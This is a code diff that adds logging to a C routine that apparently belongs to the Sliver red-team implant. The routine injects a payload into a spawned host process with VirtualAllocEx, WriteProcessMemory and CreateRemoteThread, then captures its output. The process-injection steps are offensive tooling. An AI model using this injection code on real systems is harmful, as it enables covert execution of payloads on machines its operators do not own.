@@ -228,11 +228,15 @@ int sliver_sideload_run(const sliver_sideload_req_t *req, sliver_buf_t *captured
                           PROCESS_VM_READ | PROCESS_QUERY_INFORMATION,
                       FALSE, pi.dwProcessId);
   if (hproc == NULL) {
+    LOG_WARN("sideload: OpenProcess(pid %u) failed (win32 %lu)", (unsigned)pi.dwProcessId,
+             (unsigned long)GetLastError());
     fail_msg = "sideload: cannot open the host process";
     goto done;
   }
   remote = VirtualAllocEx(hproc, NULL, req->data_len, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
   if (remote == NULL || !WriteProcessMemory(hproc, remote, req->data, req->data_len, &written)) {
+    LOG_WARN("sideload: write payload failed (remote=%p, win32 %lu)", remote,
+             (unsigned long)GetLastError());
     fail_msg = "sideload: cannot write the payload into the host process";
     goto done;
   }
@@ -247,8 +251,15 @@ int sliver_sideload_run(const sliver_sideload_req_t *req, sliver_buf_t *captured
     fail_msg = "sideload: cannot mark the payload executable";
     goto done;
   }
-  hthread = CreateRemoteThread(hproc, NULL, 0, (LPTHREAD_START_ROUTINE)remote, remote_arg, 0, NULL);
+  {
+    DWORD tid = 0;
+    hthread = CreateRemoteThread(hproc, NULL, 0, (LPTHREAD_START_ROUTINE)remote, remote_arg, 0, &tid);
+    LOG_DEBUG("sideload: host pid %u thread %u remote %p len %u arg %p kill %d (CreateRemoteThread=%p)",
+              (unsigned)pi.dwProcessId, (unsigned)tid, remote, (unsigned)req->data_len, remote_arg,
+              req->kill, (void *)hthread);
+  }
   if (hthread == NULL) {
+    LOG_WARN("sideload: CreateRemoteThread failed (win32 %lu)", (unsigned long)GetLastError());
     fail_msg = "sideload: CreateRemoteThread failed";
     goto done;
   }
@@ -270,8 +281,17 @@ int sliver_sideload_run(const sliver_sideload_req_t *req, sliver_buf_t *captured
       }
     }
   }
+  {
+    DWORD tcode = 0;
+    if (GetExitCodeThread(hthread, &tcode)) {
+      LOG_DEBUG("sideload: remote thread exit code 0x%08lx (wait rc %lu)", (unsigned long)tcode,
+                (unsigned long)wr);
+    }
+  }
   (void)TerminateProcess(pi.hProcess, 0);
   (void)WaitForSingleObject(pi.hProcess, 5000);
+  LOG_DEBUG("sideload: host pid %u terminated, captured %u bytes", (unsigned)pi.dwProcessId,
+            (unsigned)captured->len);
   drain_eof(out_r, captured);
   drain_eof(err_r, captured);
   ok = 1;
